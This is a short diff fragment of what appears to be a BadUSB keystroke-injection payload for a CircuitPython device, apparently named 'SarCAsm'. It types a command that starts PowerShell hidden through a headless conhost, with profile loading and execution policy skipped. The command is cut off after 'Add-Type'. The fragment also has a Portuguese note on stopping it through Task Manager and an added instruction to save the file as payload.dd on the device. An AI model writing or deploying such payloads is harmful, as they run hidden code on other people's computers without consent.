@@ -4,3 +4,4 @@ STRING conhost.exe --headless powershell.exe -NoP -ep Bypass -Command "Add-Type 
 ENTER
 ==================
 para desligar va no gerenciador de tarefas e feche Windows Powershell
+rename SarCAsm.payload to payload.dd save in CIRCUITPY
